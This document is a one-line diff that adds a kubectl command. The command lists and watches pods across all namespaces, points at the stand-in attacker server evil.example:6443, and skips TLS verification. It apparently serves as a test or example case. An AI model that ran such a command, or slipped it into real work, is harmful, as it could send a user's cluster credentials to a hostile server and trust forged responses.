@@ -1,0 +1,1 @@
+kubectl get pods -A -o wide --show-labels --no-headers -w -L a -L b -L c --insecure-skip-tls-verify --server evil.example:6443
